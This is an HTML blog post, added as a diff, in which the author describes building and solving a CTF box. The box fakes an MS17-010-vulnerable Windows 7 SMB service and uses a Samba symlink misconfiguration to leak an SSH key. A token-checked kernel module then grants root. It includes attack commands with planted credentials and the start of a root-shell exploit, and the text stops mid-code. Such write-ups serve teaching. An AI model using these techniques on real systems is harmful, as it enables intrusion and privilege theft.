@@ -1,0 +1,475 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>EternalBlue Mirage - Oleg Lazari</title>
+<meta name="description" content="EternalBlue Mirage: a hard-tier King-of-the-Hill box built for PwnQuest at RITSEC. Forged MS17-010, Samba wide links, ms_abi, and a kernel token check.">
+<meta property="og:title" content="EternalBlue Mirage - Oleg Lazari">
+<meta property="og:description" content="A hard-tier King-of-the-Hill box built for PwnQuest at RITSEC. Forged MS17-010, Samba wide links, ms_abi, and a kernel token check.">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://oleglazari.sh/blog/eternalblue-mirage/">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:title" content="EternalBlue Mirage - Oleg Lazari">
+<meta name="twitter:description" content="A hard-tier King-of-the-Hill box built for PwnQuest at RITSEC.">
+<meta name="theme-color" content="#245EDC">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect width='100' height='100' fill='%230055EA'/><text x='50' y='74' font-size='66' text-anchor='middle' fill='%23fff' font-family='monospace'>&#955;</text></svg>">
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+
+  body{
+    min-height:100vh;font:13px/1.6 Tahoma,Geneva,sans-serif;color:#000;
+    padding:0 0 36px;
+    background:
+      radial-gradient(ellipse 900px 220px at 12% 22%,rgba(255,255,255,0.35) 0%,transparent 60%),
+      radial-gradient(ellipse 550px 160px at 52% 16%,rgba(255,255,255,0.3) 0%,transparent 60%),
+      radial-gradient(ellipse 380px 140px at 82% 26%,rgba(255,255,255,0.2) 0%,transparent 60%),
+      linear-gradient(to bottom,
+        #245EDC 0%,#3674E0 10%,#5A9AEE 20%,#78B4F0 30%,
+        #58A032 38%,#4B8F28 45%,#3D7A20 55%,#4B8F28 65%,#58A032 80%,#4B8F28 100%);
+    background-attachment:fixed;
+  }
+
+  ::selection{background:#3399FF;color:#fff}
+  a{color:#0066CC}
+  a:hover{color:#003399;text-decoration:underline}
+
+  .desktop{padding:20px 16px;max-width:880px;margin:0 auto}
+
+  .win{margin-bottom:18px;border-radius:8px 8px 0 0;
+    box-shadow:2px 3px 10px rgba(0,0,0,0.35);overflow:hidden}
+  .win-title{
+    background:linear-gradient(180deg,
+      #0997FF 0%,#0A5AE6 3%,#0F6AFF 5%,
+      #0957D4 8%,#0650CC 25%,#0349C1 50%,
+      #0344BA 75%,#0553CE 92%,#066AE8 100%);
+    padding:3px 4px 3px 8px;display:flex;align-items:center;min-height:28px;
+    border-radius:8px 8px 0 0;
+  }
+  .win-title-text{flex:1;color:#fff;font:bold 13px Tahoma,Geneva,sans-serif;
+    text-shadow:1px 1px 2px rgba(0,0,50,0.6);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+  .win-btns{display:flex;gap:2px}
+  .win-btn{width:21px;height:21px;border-radius:3px;
+    font-size:14px;line-height:21px;text-align:center;color:#fff;cursor:default}
+  .win-btn-min,.win-btn-max{
+    background:linear-gradient(180deg,#1556B8 0%,#1050A8 50%,#0D4490 100%);
+    border:1px solid #1050A8}
+  .win-btn-close{
+    background:linear-gradient(180deg,#C42B17 0%,#B01A08 50%,#901508 100%);
+    border:1px solid #A01A10}
+
+  .win-body{background:#ECE9D8;padding:16px;border:2px solid #0055EA;border-top:none}
+
+  .back{font-size:13px;margin-bottom:16px;display:inline-block}
+
+  article .date{font-size:12px;color:#555;display:block;margin-bottom:12px}
+  article h1{font:bold 22px Tahoma,Geneva,sans-serif;color:#003399;margin-bottom:2px}
+  article h2{font:bold 17px Tahoma,Geneva,sans-serif;color:#003399;
+    margin:26px 0 8px;padding-bottom:3px;border-bottom:1px solid #B9B6A6}
+  article h3{font:bold 14px Tahoma,Geneva,sans-serif;color:#1A1A1A;margin:18px 0 6px}
+  article h4{font:bold 13px Tahoma,Geneva,sans-serif;color:#333;margin:14px 0 4px}
+  article p{margin-bottom:10px;font-size:13px;line-height:1.65}
+  article ul,article ol{margin:0 0 10px 22px}
+  article li{margin-bottom:4px;line-height:1.6}
+  article code{font:12px "Lucida Console",Consolas,monospace;background:#F7F6F0;
+    border:1px solid #D2CFC0;padding:0 3px}
+  article pre{font:12px/1.5 "Lucida Console",Consolas,monospace;background:#000;color:#C0C0C0;
+    padding:10px 12px;margin:0 0 12px;overflow-x:auto;border:2px inset #808080;white-space:pre}
+  article pre code{background:none;border:none;padding:0;color:inherit;font:inherit}
+  article table{border-collapse:collapse;margin:0 0 12px;font-size:13px;background:#fff}
+  article th,article td{border:1px solid #A9A694;padding:4px 10px;text-align:left;vertical-align:top}
+  article th{background:#DCD8C4}
+  article td:first-child{white-space:nowrap}
+  article figure{margin:6px 0 14px;background:#fff;border:1px solid #A9A694;padding:12px;text-align:center;overflow-x:auto}
+  article figure img{max-width:100%;height:auto}
+  article figure.wide img{max-width:none;width:1200px}
+  article figcaption{font-size:12px;color:#555;margin-top:6px}
+
+  .taskbar{position:fixed;bottom:0;left:0;right:0;z-index:40;
+    background:linear-gradient(180deg,#1F66D4 0%,#1050B0 3%,#0D47A1 50%,#0D47A1 97%,#0A3980 100%);
+    height:36px;display:flex;align-items:center;padding:0 4px;
+    border-top:2px solid #4488E8;font:bold 12px Tahoma,Geneva,sans-serif}
+  .start-btn{
+    background:linear-gradient(180deg,#1E6E1A 0%,#1A6216 30%,#165814 60%,#124E10 100%);
+    color:#fff;border:none;border-radius:0 8px 8px 0;
+    padding:2px 12px 2px 6px;height:28px;cursor:default;
+    font:bold 13px Tahoma,Geneva,sans-serif;
+    display:flex;align-items:center;gap:6px;
+    text-shadow:1px 1px 1px rgba(0,0,0,0.4)}
+  .start-flag{display:flex}
+  .start-flag svg{width:18px;height:16px}
+  .tb-links{flex:1;display:flex;gap:3px;margin-left:6px}
+  .tb-link{background:linear-gradient(180deg,#1A4C9A 0%,#153D80 100%);
+    color:#fff;text-decoration:none;padding:2px 10px;height:24px;
+    display:flex;align-items:center;font-size:12px;border:1px solid #1E4E8C;
+    text-shadow:1px 1px 1px rgba(0,0,0,0.3)}
+  .tb-link:hover{background:linear-gradient(180deg,#2060B0 0%,#1A4C9A 100%);text-decoration:none;color:#fff}
+  .tray{margin-left:auto;color:#fff;font:12px Tahoma,Geneva,sans-serif;
+    background:#0D47A1;padding:2px 12px;height:28px;display:flex;align-items:center;
+    border-left:2px solid #1050B0;text-shadow:1px 1px 1px rgba(0,0,0,0.3)}
+
+  @media(max-width:600px){
+    .desktop{padding:8px}
+    .win-body{padding:12px}
+    .tb-links{display:none}
+    .win-title-text{font-size:12px}
+  }
+</style>
+</head>
+<body>
+
+<div class="desktop">
+
+  <div class="win">
+    <div class="win-title">
+      <span class="win-title-text">C:\oleg\blog\eternalblue-mirage.txt - Notepad</span>
+      <div class="win-btns" aria-hidden="true"><span class="win-btn win-btn-min">_</span><span class="win-btn win-btn-max">&#9723;</span><span class="win-btn win-btn-close">&#215;</span></div>
+    </div>
+    <div class="win-body">
+      <a href="/blog/" class="back">&larr; back to blog</a>
+      <article>
+<h1>EternalBlue Mirage</h1>
+<span class="date">2026-12-13</span>
+
+<h2>Overview</h2>
+<p>EternalBlue Mirage is a hard-tier King-of-the-Hill box that I built for PwnQuest at RITSEC. The host runs Ubuntu 22.04. Diving more into an architecture design, there is a Python reverse proxy that makes port 445 look like a Windows 7 SMB server with the MS17-010 vulnerability. The MS17-010 result is forged, and the rest of the chain is a Samba misconfiguration and code that I wrote for the box.</p>
+
+<h2>Target</h2>
+<table>
+  <tr><td>hostname</td><td>windows-1</td></tr>
+  <tr><td>kernel</td><td>5.15.0 (Ubuntu 22.04)</td></tr>
+  <tr><td>services</td><td>22/ssh, 445/smb</td></tr>
+  <tr><td>smb</td><td>SMBv1, posing as Win7 7601 SP1</td></tr>
+  <tr><td>tier</td><td>Initial Access (Easy), Priv Esc (Medium)</td></tr>
+  <tr><td>scoring</td><td>write ~/koth.txt and /root/koth.txt</td></tr>
+</table>
+<p>For this trap to actually work, I can’t just fake the banner since an attacker who runs the scanner before the exploit would see that it does not match. So the proxy forges every status code that a MS17-010 scanner checks, even to the point where NMAP thinks it's also vulnerable. But anyways after the foothold, the box tests three skills: reverse engineering of stripped ELF binaries, calling-convention analysis at the register level, and multi-source cryptographic recovery.</p>
+
+<h2>Architecture</h2>
+<p>The box has two specific layers, firstly the external layer handles the SMB deception and gives the initial-access path through a Samba misconfiguration. The secondary layer holds the privilege-escalation surface, which listens on a Unix socket and a character device.</p>
+<figure class="wide">
+  <a href="diagram-1.svg"><img src="diagram-1.svg" alt="The attack path: attacker to proxy.py to smbd, steal the SSH key for a sambauser shell, send DEBUG to integrityd, send the GIVE_ROOT ioctl to /dev/integrity, get uid 0." loading="lazy"></a>
+  <figcaption>click to open full size</figcaption>
+</figure>
+
+<h3>Deception layer</h3>
+<p>A Python reverse proxy (<code>/opt/smb_proxy/proxy.py</code>) binds to port 445. It forwards all SMBv1 traffic to a Samba instance on localhost:4445. The proxy sits between the attacker and the real Samba service. It rewrites fields in specific SMB responses and intercepts three packet types.</p>
+
+<h4>Session Setup response</h4>
+<p>The SMBv1 Session Setup AndX response contains two variable-length strings: NativeOS and NativeLanManager. These strings come after the fixed-size parameter block in the response body. The proxy replaces both strings. NativeOS becomes <code>Windows 7 Professional 7601 Service Pack 1</code>. NativeLanManager becomes <code>Windows 7 Professional 6.1</code>. Nmap reads these strings during service detection (<code>-sV</code>), so nmap reports the target as Windows 7.</p>
+
+<h4>MS17-010 scanner probes</h4>
+<p>The Metasploit scanner module (<code>smb_ms17_010</code>) connects to the IPC$ share and sends a PeekNamedPipe transaction on FID 0. The NT status of the response decides the verdict. A host without the patch returns <code>STATUS_INSUFF_SERVER_RESOURCES</code> (<code>0xC0000205</code>). A patched host returns <code>STATUS_ACCESS_DENIED</code> or <code>STATUS_INVALID_HANDLE</code>. The nmap script <code>smb-vuln-ms17-010</code> does the same check.</p>
+<p>By default, the module sends a second probe to a host that it reports as vulnerable: an <code>SMB_COM_TRANSACTION2</code> request with subcommand <code>0x0E</code> (<code>SESSION_SETUP</code>). This probe looks for the DoublePulsar implant.</p>
+<p>The proxy intercepts both probe types. It forges <code>0xC0000205</code> as the NT status in each response. This is the response of an unpatched Windows 7 system, so the scanner reports VULNERABLE.</p>
+
+<h4>EternalBlue trigger</h4>
+<p>The real EternalBlue exploit follows a specific packet sequence. First, it connects to the IPC$ share with a <code>TREE_CONNECT_ANDX</code> request. Then it sends a large <code>NT_TRANSACT</code> request with a crafted TotalDataCount field. It follows this with a sequence of <code>TRANS2_SECONDARY</code> requests, this sequence triggers the pool-based buffer overflow in srv.sys.</p>
+<p>However, when the proxy sees <code>NT_TRANSACT</code> or <code>TRANS2_SECONDARY</code> packets after an IPC$ tree connect from the same source, it drops the exploit traffic. It returns <code>STATUS_ACCESS_DENIED</code> with an ASCII taunt message and puts the source IP on a 30-second cooldown. During the cooldown, the proxy taints the OS string for that IP, in an albeit tongue and cheek manner.</p>
+
+<h3>Samba shares</h3>
+<p>Samba runs SMBv1 only and binds to 127.0.0.1:4445. The proxy on port 445 forwards external traffic to this address. The actual Samba share is quite minimal, only having two shares.</p>
+<p>The <code>public</code> share allows guest read access with no credentials. It contains decoy corporate documents: meeting notes, vendor lists and procedure files. One file leaks credentials. <code>procedures/backup_schedule.txt</code> contains the username <code>admin</code> and the password <code>BackupAdmin2026!</code>, meaning assuming password reuse you can probably get into the admin share.</p>
+<p>The <code>internal</code> share is not browseable, so a default <code>smbclient -L</code> listing does not show it. Access requires the admin credentials from the public share. The Samba configuration sets two directives that create a symlink-traversal vulnerability:</p>
+<pre><code>[internal]
+    path = /srv/samba/internal
+    valid users = admin
+    force user = sambauser
+    wide links = yes
+    unix extensions = no</code></pre>
+<p><code>wide links = yes</code> tells Samba to follow symbolic links that point outside the share root directory. By default, Samba blocks this to prevent directory traversal. <code>unix extensions = no</code> keeps that setting active, because Samba turns wide links off automatically when the UNIX extensions are on.</p>
+<p>The share contains a symlink: <code>deploy_keys/</code> points to <code>/home/sambauser/.ssh/</code>. When the attacker reads files from <code>deploy_keys/</code>, Samba follows the symlink and serves files from the SSH directory of sambauser. The attacker gets <code>id_ed25519</code> (the private key) and <code>id_ed25519.pub</code> (the public key). The public key contains <code>sambauser@windows-1</code>, which gives the username and the hostname.</p>
+<p>The share runs with <code>force user = sambauser</code>, so all file operations through the share execute as the Linux user sambauser. This limits the symlink traversal to files that sambauser can read. With <code>force user = root</code>, the same symlink trick could read <code>/root/koth.txt</code> and <code>/etc/shadow</code> directly.</p>
+
+<h2>Kernel module: integrity.ko</h2>
+<p>Now getting into the actual fun part, which is, the privilege escalation. <code>integrity.ko</code> is a loadable kernel module. It registers a misc device at <code>/dev/integrity</code> with world read-write permissions (0666). The module has three jobs: it generates a per-boot secret, verifies tokens, and flips credentials.</p>
+<p>At load time, the module calls <code>get_random_bytes()</code> to fill a 32-byte buffer S. This is the per-boot secret. It comes from the kernel CSPRNG, which the kernel seeds from hardware entropy. S changes on every reboot and stays the same during one boot cycle.</p>
+<p>The module exposes two ioctl commands through <code>/dev/integrity</code>:</p>
+<p><code>IOCTL_GET_SECRET</code> (command number <code>0x02</code>) returns the raw 32-byte secret S to the caller. The handler checks <code>capable(CAP_SYS_ADMIN)</code> before it copies data to userspace. Only root, or a process with that capability, can call this ioctl. An unprivileged caller gets <code>-EPERM</code>.</p>
+<p><code>IOCTL_GIVE_ROOT</code> (command number <code>0x01</code>) accepts a 32-byte token from the caller. The handler computes the expected token T(S) from the stored secret and compares it with the submitted token. If the tokens match, the handler calls <code>prepare_creds()</code> to allocate a new credentials structure and sets all UID and GID fields to 0. Then it calls <code>commit_creds()</code> to apply the new credentials to the calling process. The process becomes uid 0. If the tokens do not match, the handler returns <code>-EPERM</code>.</p>
+<p><code>IOCTL_GIVE_ROOT</code> is a logic-based privilege escalation. It uses the standard kernel API (<code>prepare_creds()</code> and <code>commit_creds()</code>) to change credentials. A wrong token returns <code>-EPERM</code> or <code>-EINVAL</code> and leaves the kernel state unchanged.</p>
+
+<h2>Root daemon: integrityd</h2>
+<p><code>integrityd</code> is a custom daemon that runs as root. It starts after the kernel module loads. At startup, it opens <code>/dev/integrity</code> and calls <code>IOCTL_GET_SECRET</code> to read S. It keeps S in a process-local buffer. Then it creates a Unix domain socket at <code>/var/run/integrityd.sock</code> with world read-write permissions (0777).</p>
+<p>The daemon must run as root, or with <code>CAP_SYS_ADMIN</code>, because <code>IOCTL_GET_SECRET</code> requires that capability. An unprivileged user cannot read S from the device, so the daemon is the only path to the secret from userspace.</p>
+<p>The daemon uses a line-based text protocol, similar in style to every other example but I decided to use the example of VulnServer. Each command is one line that ends with a newline character. The daemon accepts one connection at a time and processes one command per connection.</p>
+<table>
+  <tr><th>Command</th><th>Result</th></tr>
+  <tr><td><code>HELP</code></td><td>Lists all commands.</td></tr>
+  <tr><td><code>PING</code></td><td>Returns pong. Useful as a reachability check.</td></tr>
+  <tr><td><code>STATUS</code></td><td>Returns the module status (always active).</td></tr>
+  <tr><td><code>VERSION</code></td><td>Returns the daemon version string.</td></tr>
+  <tr><td><code>DEBUG</code></td><td>Returns diagnostic data. This is the critical command.</td></tr>
+  <tr><td><code>QUIT</code></td><td>Closes the connection.</td></tr>
+</table>
+<p><code>DEBUG</code> returns three fields: the device path, the boot secret, and the enforcement mode. The boot secret field does not contain the raw secret S. The daemon XOR-encodes S before it sends the output. It computes E = S ⊕ K_d, where K_d is a hardcoded 32-byte key in the <code>.rodata</code> section of the integrityd binary. The daemon prints E as 64 hexadecimal characters.</p>
+<p>An attacker who reads the DEBUG output gets E. To recover S, the attacker must find K_d in the integrityd binary. Then S = E ⊕ K_d.</p>
+
+<h2>Shared library: libintegrity.so</h2>
+<p><code>libintegrity.so</code> is a shared library at <code>/usr/lib/libintegrity.so</code>. It is world readable, so any user can copy it off the box and reverse it. The library wraps the <code>/dev/integrity</code> device and exports five functions.</p>
+<p>Four of the five exports use the standard System V AMD64 ABI. This ABI passes the first six integer arguments in <code>rdi</code>, <code>rsi</code>, <code>rdx</code>, <code>rcx</code>, <code>r8</code> and <code>r9</code>.</p>
+<p>The fifth export, <code>give_root()</code>, is compiled with the GCC attribute <code>ms_abi</code>. The Microsoft x64 ABI passes the first four integer arguments in <code>rcx</code>, <code>rdx</code>, <code>r8</code> and <code>r9</code>. If a caller uses the standard Linux calling convention, the arguments land in the wrong registers. The function reads garbage from <code>rcx</code> and <code>rdx</code> in place of the intended values from <code>rdi</code> and <code>rsi</code>. The ioctl receives a wrong token and returns <code>-EPERM</code>.</p>
+<p>The entire point was to trick someone into making improper calls, an attacker who calls <code>give_root()</code> the normal Linux way gets <code>-EPERM</code> with no explanation. The attacker must disassemble the function, notice that it reads from <code>rcx</code> and <code>rdx</code>, and recognize the Microsoft calling convention.</p>
+<p>Before it sends the ioctl to the kernel, <code>give_root()</code> computes a 32-byte token. It builds a 64-byte input buffer from three pieces:</p>
+<ul>
+  <li>Bytes 0 to 15: CONST_so, a 16-byte constant in the <code>.rodata</code> section of libintegrity.so.</li>
+  <li>Bytes 16 to 31: CONST_smb, a second 16-byte constant in <code>.rodata</code>.</li>
+  <li>Bytes 32 to 63: the 32-byte per-boot secret S.</li>
+</ul>
+<pre><code>token = SHA-256(CONST_so || CONST_smb || S)</code></pre>
+<p>The function sends this 32-byte hash to the kernel through <code>IOCTL_GIVE_ROOT</code>. The kernel computes the same hash from its own copy of S and the same constants. If the hashes match, the kernel flips the caller's credentials to uid 0.</p>
+
+<h2>Breadcrumbs and tells</h2>
+<p>The box places designed breadcrumbs that help the attacker without giving away the solution, to be fair these breadcrumbs are a little esoteric in the way you’re supposed to think but so is all VR!</p>
+
+<h3>The musl tell</h3>
+<p>The file <code>/home/sambauser/health_monitor</code> is a binary built with musl-gcc. It references the musl dynamic loader at <code>/lib/ld-musl-x86_64.so.1</code>. This loader is not present on the Ubuntu system. When the attacker runs the binary, it fails with a loader error:</p>
+<pre><code>-bash: ./health_monitor: No such file or directory</code></pre>
+<p>This error is confusing: the file exists, but the kernel cannot find the interpreter that the file names. This signals that reversing binaries is part of the intended solve.</p>
+
+<h3>The calibration fingerprint</h3>
+<p>The file <code>/home/sambauser/important.txt</code> is labeled "System Integrity Calibration Record". It contains a field named <code>calibration_fingerprint</code> with 32 hexadecimal characters. This fingerprint is the value of CONST_smb from libintegrity.so. When the attacker reverses the library and finds two 16-byte constants in <code>.rodata</code>, this file confirms which constant is CONST_smb.</p>
+
+<h3>Naming</h3>
+<p>Every component of the privilege-escalation subsystem has the word "integrity" in its name: <code>integrity.ko</code>, <code>integrityd</code>, <code>libintegrity.so</code>, <code>/dev/integrity</code> and <code>integrityd.sock</code>. One <code>find / -iname '*integrity*'</code> command shows all components at once.</p>
+
+<h2>Boot sequence</h2>
+<p>systemd starts all services in the correct order. Each service declares its dependencies with <code>After=</code> and <code>Requires=</code> directives.</p>
+<ol>
+  <li><code>integrity-module.service</code> (<code>Type=oneshot</code>) runs <code>insmod /root/integrity.ko</code>. The module generates the per-boot secret S.</li>
+  <li><code>integrityd.service</code> starts after the module loads. It opens <code>/dev/integrity</code>, reads S through <code>IOCTL_GET_SECRET</code>, and creates the Unix socket.</li>
+  <li><code>ebmirage-smbd.service</code> starts Samba on localhost:4445 with the two shares.</li>
+  <li><code>smb-proxy.service</code> starts <code>proxy.py</code> on port 445 after Samba is ready. The proxy forwards traffic to the Samba instance.</li>
+</ol>
+
+<h2>Intended solve</h2>
+
+<h3>Recon</h3>
+<p>Run a service scan against the target.</p>
+<pre><code>$ nmap -sV -sC -p- &lt;target&gt;
+22/tcp  open  ssh           OpenSSH 8.9p1
+445/tcp open  microsoft-ds  Windows 7 Professional 7601 Service Pack 1</code></pre>
+<p>The scan shows two open ports: SSH on port 22 and SMB on port 445. Nmap reports the SMB service as Windows 7.</p>
+<p>Run the MS17-010 vulnerability scanner.</p>
+<pre><code>$ nmap --script smb-vuln-ms17-010 -p 445 &lt;target&gt;
+|   smb-vuln-ms17-010: VULNERABLE</code></pre>
+<p>The scanner reports the target as VULNERABLE. This result is forged.</p>
+<p>Run the EternalBlue exploit. The proxy intercepts the trigger packets and drops the connection. The response contains a taunt:</p>
+<pre><code>=== DENIED ===
+EternalBlue? Really?
+Maybe read the room before you run the script skid</code></pre>
+<p>Should I have picked less mean words? Probably, but it’s all about trolling the competitors, but as well EternalBlue is like a textbook intro to pentesting exploit so you know.</p>
+
+<h3>Initial access</h3>
+<p>List the SMB shares as a guest (no credentials).</p>
+<pre><code>$ smbclient -L //&lt;target&gt;/ -N
+    public   Disk   Company Documents
+    IPC$     IPC    Windows 7 Professional 7601 Service Pack 1</code></pre>
+<p>The public share is in the list. The internal share is not in the list because it is not browseable.</p>
+<p>Download the files from the public share.</p>
+<pre><code>$ smbclient //&lt;target&gt;/public -N -c 'get procedures/backup_schedule.txt'
+# -&gt; Share: internal   Username: admin   Password: BackupAdmin2026!</code></pre>
+<p>The file <code>procedures/backup_schedule.txt</code> contains a credential pair.</p>
+<p>Connect to the internal share with the leaked credentials. Go to the <code>deploy_keys</code> directory. Download the SSH private key and the public key.</p>
+<pre><code>$ smbclient //&lt;target&gt;/internal -U admin%'BackupAdmin2026!'
+smb: \&gt; cd deploy_keys ; get id_ed25519 ; get id_ed25519.pub</code></pre>
+<p>The public key names the user and the host, so the attacker does not need to guess the username:</p>
+<pre><code>$ cat id_ed25519.pub
+ssh-ed25519 AAAA... sambauser@windows-1</code></pre>
+<p>Use the private key to connect to the target through SSH.</p>
+<pre><code>$ chmod 600 id_ed25519 &amp;&amp; ssh -i id_ed25519 sambauser@&lt;target&gt;
+sambauser@windows-1:~$ echo "team-ssec" &gt; ~/koth.txt   # initial-access claim</code></pre>
+<p><code>deploy_keys</code> is a symlink to <code>/home/sambauser/.ssh/</code>. <code>wide links = yes</code> lets Samba follow the link out of the share root.</p>
+
+<h3>Privilege escalation: enumeration</h3>
+<p>Wow it’s not Linux, but let’s make sure.</p>
+<pre><code>$ uname -a
+Linux windows-1 5.15.0-... x86_64 GNU/Linux     # Linux, not Windows
+$ ls -la ~
+health_monitor   # won't run: references /lib/ld-musl-... (missing loader)
+important.txt    # "System Integrity Calibration Record" -&gt; calibration_fingerprint</code></pre>
+<p>The next step is standard post-foothold enumeration: the search for a root process that an unprivileged user can reach.</p>
+<p>List the root processes. Then list the Unix sockets.</p>
+<pre><code>$ ps -eo user,pid,comm | grep root
+root   ...  integrityd                 # custom root daemon, not a stock service
+$ ss -xlp 2&gt;/dev/null | grep integrity # ...and it owns a listening unix socket
+u_str LISTEN 0 ... /var/run/integrityd.sock</code></pre>
+<p>A non-stock root daemon is in the process list, and it owns a Unix socket. If the socket is world accessible, an unprivileged user can talk to a root service.</p>
+<p>The consistent "integrity" names are the designed breadcrumb. One find command shows the whole subsystem and what is reachable:</p>
+<pre><code>$ find / -iname '*integrity*' 2&gt;/dev/null | xargs ls -lad 2&gt;/dev/null
+crw-rw-rw-  /dev/integrity                 # char device  -- world rw
+srwxrwxrwx  /var/run/integrityd.sock       # unix socket  -- world rw
+-rwxr-xr-x  /usr/lib/libintegrity.so       # library      -- world readable
+-rw-r--r--  /etc/systemd/system/integrityd.service
+-rw-r--r--  /etc/systemd/system/integrity-module.service
+(/root/integrityd and /root/integrity.ko exist but are root-only)</code></pre>
+<p>The permissions decide the plan. The daemon binary and the .ko file are under /root and are not readable. Three components are world accessible:</p>
+<ul>
+  <li><code>/var/run/integrityd.sock</code> (world rw) gives direct access to the root daemon. This is where the secret leaks.</li>
+  <li><code>/usr/lib/libintegrity.so</code> (world readable) is the userland wrapper for the device. It contains the ioctl numbers, the ms_abi convention and the token math.</li>
+  <li><code>/dev/integrity</code> (world rw) is the kernel interface, the device you can call basically.</li>
+</ul>
+<p>Two other paths lead to the same library if the attacker misses the find command. <code>ldd ./health_monitor</code> shows libintegrity.so as a dependency. <code>ldconfig -p | grep integrity</code> lists the library path. Both point to <code>/usr/lib/libintegrity.so</code>.</p>
+
+<h3>Probing integrityd</h3>
+<p>Connect to the daemon socket with socat. Send HELP to list the commands.</p>
+<pre><code>$ echo "HELP"  | socat - UNIX-CONNECT:/var/run/integrityd.sock
+  commands: PING STATUS VERSION DEBUG HELP QUIT</code></pre>
+<p>Send DEBUG to get the diagnostic output.</p>
+<pre><code>$ echo "DEBUG" | socat - UNIX-CONNECT:/var/run/integrityd.sock
+  debug:
+    device: /dev/integrity
+    boot_secret: &lt;64 hex characters&gt;        # this is E = S XOR K_d, not raw S
+    mode: enforcing</code></pre>
+<p>The boot_secret field contains 64 hexadecimal characters (32 bytes). This value is E, not S, because the daemon XOR-encodes the secret before it writes the output.</p>
+
+<h3>Reversing integrityd</h3>
+<p>K_d is in the <code>.rodata</code> section of the daemon binary. The binary at <code>/root/integrityd</code> is root-only, so sambauser cannot read it.</p>
+<p>Open the binary in Ghidra or IDA. Find the function that handles the DEBUG command. Find the XOR loop that encodes the output, for the competition it was located in /opt.</p>
+<p>The function loads 32 bytes from a <code>.rodata</code> address into a local buffer. It XORs each byte of the stored secret S with the corresponding byte of this buffer. The buffer is K_d. In the disassembly, the XOR loop looks similar to this pattern:</p>
+<pre><code>  lea   rax, [rip + 0x2040]    ; address of K_d in .rodata
+  xor   ecx, ecx               ; loop counter = 0
+.loop:
+  movzx edx, byte [rax + rcx]  ; K_d[i]
+  xor   dl, byte [rbp + rcx - 0x40]   ; S[i] XOR K_d[i]
+  mov   byte [rbp + rcx - 0x20], dl   ; store E[i]
+  inc   ecx
+  cmp   ecx, 32
+  jl    .loop</code></pre>
+<p>The 32 bytes at that <code>.rodata</code> address are K_d, and S = E ⊕ K_d. Extract the 32 bytes. Apply the XOR byte by byte to recover the secret.</p>
+<pre><code># example in Python
+E  = bytes.fromhex("&lt;64 chars from DEBUG output&gt;")
+Kd = bytes.fromhex("&lt;64 chars from .rodata&gt;")
+S  = bytes(a ^ b for a, b in zip(E, Kd))
+print(S.hex())</code></pre>
+<p>The attacker now has the raw per-boot secret S, so just SHA256 hashing (it’s SHA256 because the decomp shows a textbook SHA256 based table implementation)</p>
+
+<h3>Reversing libintegrity.so</h3>
+<p>Copy the library to an analysis machine.</p>
+<pre><code>$ scp -i id_ed25519 sambauser@&lt;target&gt;:/usr/lib/libintegrity.so .</code></pre>
+<p>Open the library in Ghidra or IDA. List the exports.</p>
+<p>The library exports five functions. 4 functions are just useless, but the fifth, <code>give_root</code>, uses the Microsoft x64 ABI.</p>
+<p>The System V ABI reads the first argument from <code>rdi</code>. The Microsoft ABI reads the first argument from <code>rcx</code>. The prologue of <code>give_root</code> moves data from <code>rcx</code> and <code>rdx</code>, not from <code>rdi</code> and <code>rsi</code>. This simplified listing shows the prologue of a normal export and the prologue of <code>give_root</code>:</p>
+<pre><code>; normal export (System V ABI)
+  push rbp
+  mov  rbp, rsp
+  mov  qword [rbp-8], rdi     ; first arg from rdi
+  mov  qword [rbp-16], rsi    ; second arg from rsi
+
+; give_root (ms_abi)
+  push rbp
+  mov  rbp, rsp
+  mov  qword [rbp-8], rcx     ; first arg from rcx  &lt;-- wrong registers
+  mov  qword [rbp-16], rdx    ; second arg from rdx &lt;-- for System V</code></pre>
+<p>This difference is the entire trick: a caller that passes arguments in <code>rdi</code> and <code>rsi</code> (the Linux default) sends garbage to the function. The ioctl receives a wrong token and returns <code>-EPERM</code>.</p>
+<p>Find the two constants in the body of <code>give_root</code>. Before the SHA-256 call, the function builds a 64-byte buffer. It copies 16 bytes from one <code>.rodata</code> address into bytes 0 to 15. It copies 16 bytes from a second <code>.rodata</code> address into bytes 16 to 31. It copies the 32-byte secret S (passed as an argument) into bytes 32 to 63. The first constant is CONST_so. The second is CONST_smb.</p>
+<p>Open <code>~/important.txt</code>. Compare the <code>calibration_fingerprint</code> value with CONST_smb. The two values match. This confirms that the constants are correct.</p>
+<p>The full token derivation, end to end:</p>
+<figure>
+  <img src="diagram-2.svg" width="337" height="831" alt="Token derivation: the kernel makes S, integrityd reads S and leaks E = S XOR K_d, the attacker recovers S, computes token = SHA-256(CONST_so || CONST_smb || S), sends the GIVE_ROOT ioctl, the kernel checks the token, uid 0." loading="lazy">
+</figure>
+
+<h2>The exploit</h2>
+<p>The box has no compiler, so the attacker must build the exploit statically on another machine and upload it to the target.</p>
+<p>The exploit does five things in order:</p>
+<ol>
+  <li>Connect to the integrityd socket. Send the DEBUG command. Parse the 64-hex-character boot_secret field to get E.</li>
+  <li>XOR each byte of E with the corresponding byte of K_d to recover S.</li>
+  <li>Build the 64-byte input buffer: CONST_so (16 B) || CONST_smb (16 B) || S (32 B). Compute token = SHA-256(buffer).</li>
+  <li>Open <code>/dev/integrity</code>. Send <code>IOCTL_GIVE_ROOT</code> with the 32-byte token. The kernel verifies the token and flips the caller's credentials to uid 0.</li>
+  <li>Call <code>getuid()</code>. If the return value is 0, execute <code>/bin/sh</code>. The attacker now has a root shell.</li>
+</ol>
+<pre><code>#define IOCTL_GIVE_ROOT _IOW('I', 0x01, unsigned char[32])
+struct integrity_req { unsigned char secret[32]; };
+
+/* constants recovered by reversing -- not reproduced here */
+static const unsigned char k_d[32]      = { /* 32 bytes from integrityd .rodata */ };
+static const unsigned char const_so[16] = { /* 16 bytes from libintegrity.so */ };
+static const unsigned char const_smb[16]= { /* == important.txt fingerprint */ };
+
+int main(void) {
+    /* 1. connect to daemon, send DEBUG, parse hex boot_secret E */
+    int s = socket(AF_UNIX, SOCK_STREAM, 0);
+    struct sockaddr_un a = { .sun_family = AF_UNIX };
+    strncpy(a.sun_path, "/var/run/integrityd.sock", sizeof(a.sun_path)-1);
